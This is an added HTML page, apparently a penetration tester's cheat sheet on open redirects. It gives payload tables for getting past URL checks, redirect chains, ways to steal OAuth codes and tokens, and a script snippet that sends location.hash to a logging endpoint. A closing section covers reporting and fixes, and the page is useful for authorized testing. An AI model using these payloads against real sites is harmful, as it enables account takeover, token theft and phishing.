@@ -1,0 +1,258 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Open redirect — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">Open <span>redirect</span></div>
+  <span class="tag">Open redirect reference · by what the check looks at</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Open redirect — Reference</h1>
+    <div class="sub">The site sends its visitor wherever a parameter says. What the visitor carries goes along</div>
+  </div>
+  <div id="content">
+<p>A practical reference for <strong>open redirects</strong>: finding them, getting past the checks, and turning them into something worth reporting. The bypasses depend on how <strong>browsers</strong> read an address, so test them in a browser, not only with curl. Use only on systems you are authorized to test.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Find the parameter: next= url= redirect= return= returnTo= continue= dest= goto= to= r= u=</span><span class="ln">   (logins, logouts, language switches, "leaving this site" pages, click counters, OAuth).</span><span class="ln">2. Give it another site and read the Location header: curl -si.</span><span class="ln">3. Refused? Find out what the check looks at: the start, the host, the whole text.</span><span class="ln">4. Try the forms below, and open each one in a browser: the check and the browser must disagree.</span><span class="ln">5. What travels with the redirect? A token, a code, a session, the Referer.</span><span class="ln">6. No way past the check: look for a second redirect on the same site and chain them.</span></code></pre>
+<h1 id="what-it-is">What it is</h1>
+<pre><code><span class="ln">curl -si 'http://TARGET/login?next=http://ATTACKER/' | grep -i '^location'</span></code></pre>
+<table>
+<thead><tr><th>Kind</th><th>How to spot it</th></tr></thead>
+<tbody>
+<tr><td><code>Location</code> header (301, 302, 303, 307, 308)</td><td><code>curl -si</code></td></tr>
+<tr><td><code>&lt;meta http-equiv="refresh" content="0;url=…"&gt;</code></td><td>the page's source</td></tr>
+<tr><td>JavaScript: <code>location = …</code>, <code>location.replace(…)</code>, <code>window.open(…)</code></td><td>the page's scripts. <code>javascript:alert(1)</code> as the target makes it XSS</td></tr>
+<tr><td>a hidden form field that is used after the POST (<code>&lt;input name="next"&gt;</code>)</td><td>the form</td></tr>
+</tbody>
+</table>
+<h1 id="starts-with-a-slash">It has to start with a slash</h1>
+<table>
+<thead><tr><th>Form</th><th>Why it works</th></tr></thead>
+<tbody>
+<tr><td><code>//ATTACKER/</code></td><td>scheme-relative: the browser keeps the scheme and changes the host</td></tr>
+<tr><td><code>/\ATTACKER/</code> · <code>\/ATTACKER/</code> · <code>\\ATTACKER/</code></td><td>browsers read <code>\</code> as <code>/</code> in web addresses</td></tr>
+<tr><td><code>/%09/ATTACKER/</code> · <code>/%0a/ATTACKER/</code></td><td>browsers remove tabs and line breaks before reading. In a <code>Location</code> header only the tab survives the trip</td></tr>
+<tr><td><code>///ATTACKER/</code> · <code>////ATTACKER/</code></td><td>against a check that looks for exactly two slashes, or a parser that sees an empty host</td></tr>
+<tr><td><code>/%2f/ATTACKER/</code> · <code>/%5cATTACKER/</code></td><td>when the application decodes once more than the check</td></tr>
+<tr><td><code>https:ATTACKER</code> (no slashes)</td><td>the other scheme than the page's: the browser fills the slashes in</td></tr>
+</tbody>
+</table>
+<h1 id="looks-for-the-site">It looks for the site</h1>
+<table>
+<thead><tr><th>The check</th><th>Gets through</th></tr></thead>
+<tbody>
+<tr><td>contains <code>trusted.com</code></td><td><code>http://ATTACKER/?trusted.com</code> · <code>http://ATTACKER/trusted.com</code> · <code>http://ATTACKER/#trusted.com</code></td></tr>
+<tr><td>starts with <code>http://trusted.com</code></td><td><code>http://trusted.com@ATTACKER/</code> · <code>http://trusted.com.ATTACKER/</code></td></tr>
+<tr><td>the host ends with <code>trusted.com</code></td><td><code>http://eviltrusted.com/</code> (a domain you register)</td></tr>
+<tr><td>the host starts with <code>trusted.</code></td><td><code>http://trusted.ATTACKER/</code></td></tr>
+<tr><td>a pattern with dots that are not escaped (<code>trusted.com</code>)</td><td><code>http://trustedxcom.ATTACKER/</code></td></tr>
+<tr><td>a pattern checked line by line (<code>^…$</code> in Ruby, the <code>m</code> flag)</td><td><code>http://ATTACKER/%0ahttp://trusted.com/</code></td></tr>
+<tr><td>a list of allowed hosts, compared after lower-casing only one side</td><td><code>http://TRUSTED.com@ATTACKER/</code></td></tr>
+</tbody>
+</table>
+<h1 id="parsers">Two parsers</h1>
+<p>The check takes the address apart with one parser, the browser with another. Where they disagree, the check approves one host and the browser visits a different one.</p>
+<table>
+<thead><tr><th>Address</th><th>The library sees</th><th>The browser goes to</th></tr></thead>
+<tbody>
+<tr><td><code>http://ATTACKER\@trusted.com/</code></td><td>host <code>trusted.com</code> (PHP <code>parse_url</code>)</td><td><code>ATTACKER</code>, path <code>/@trusted.com/</code></td></tr>
+<tr><td><code>http://ATTACKER#@trusted.com/</code></td><td>host <code>trusted.com</code> (some older parsers)</td><td><code>ATTACKER</code></td></tr>
+<tr><td><code>http://trusted.com\.ATTACKER/</code></td><td>host <code>trusted.com</code></td><td>depends: try it</td></tr>
+<tr><td><code>http://trusted.com%2f@ATTACKER/</code> · <code>http://trusted.com%00.ATTACKER/</code></td><td>varies</td><td>varies</td></tr>
+<tr><td><code>http://ATTACKER:80#@trusted.com/</code> · <code>http://trusted.com:80@ATTACKER/</code></td><td>varies</td><td><code>ATTACKER</code></td></tr>
+<tr><td><code>http://[::ffff:7f00:1]/</code> · <code>http://2130706433/</code> · <code>http://0x7f.1/</code></td><td>a host that is not on the list of refused ones</td><td>127.0.0.1</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">parse_url('http://attacker:8361\@127.0.0.1:8360/in');     // host 127.0.0.1, port 8360, user attacker, pass 8361\</span></code></pre>
+<h1 id="chains">Chains</h1>
+<p>When the check is right, the first hop stays on the site. Look for a second hop there:</p>
+<pre><code><span class="ln">/login?next=/out?to=http://ATTACKER/           a click counter, a "leaving the site" page, a short link</span><span class="ln">/login?next=/logout?return=http://ATTACKER/    another parameter with a weaker check</span><span class="ln">/login?next=/redirect/http://ATTACKER/         the target in the path</span><span class="ln">/login?next=/%2e%2e/                           a path the server itself redirects (trailing slash, case, www)</span></code></pre>
+<p>Whether the secret survives the second hop depends on that page: some pass the whole query string on, and the <code>Referer</code> header carries the first address to the next site unless a referrer policy trims it.</p>
+<h1 id="impact">What it is worth</h1>
+<table>
+<thead><tr><th>With</th><th>You get</th></tr></thead>
+<tbody>
+<tr><td>a login that appends a token, a code or a session id</td><td>the account: <code>…?code=</code>, <code>…?ticket=</code>, <code>…#access_token=</code></td></tr>
+<tr><td>OAuth, when <code>redirect_uri</code> only has to start with the registered address</td><td>the authorization code or the token</td></tr>
+<tr><td>a server-side fetch with an allow list of hosts (SSRF)</td><td>a way off the list: the trusted host redirects to the internal one</td></tr>
+<tr><td>a JavaScript redirect</td><td>XSS: <code>javascript:alert(document.domain)</code></td></tr>
+<tr><td>nothing else</td><td>a link on the real site that lands on your login page: phishing</td></tr>
+</tbody>
+</table>
+<p>A page that sends the token of whoever opens it to your server, when the token is after <code>#</code>:</p>
+<pre><code><span class="ln">&lt;script&gt;fetch('/log?' + encodeURIComponent(location.hash))&lt;/script&gt;</span></code></pre>
+<h1 id="reporting-and-fixing">Reporting and fixing</h1>
+<ul>
+<li>Show the request, the <code>Location</code> header, and what travelled with it. A redirect alone is</li>
+</ul>
+<p>often rated as informational: the secret that goes along is what makes it count.</p>
+<ul>
+<li>Do not take addresses from the request. Take a key, and look the address up in a list.</li>
+<li>If a path of the same site is all that is needed: require <code>/</code> followed by a letter or a</li>
+</ul>
+<p>digit, and nothing else at the start.</p>
+<ul>
+<li>For full addresses: parse once, compare scheme, host and port with a list, then build the</li>
+</ul>
+<p>address again from the parts that were checked.</p>
+<ul>
+<li>Never add a secret to an address that came from the request.</li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
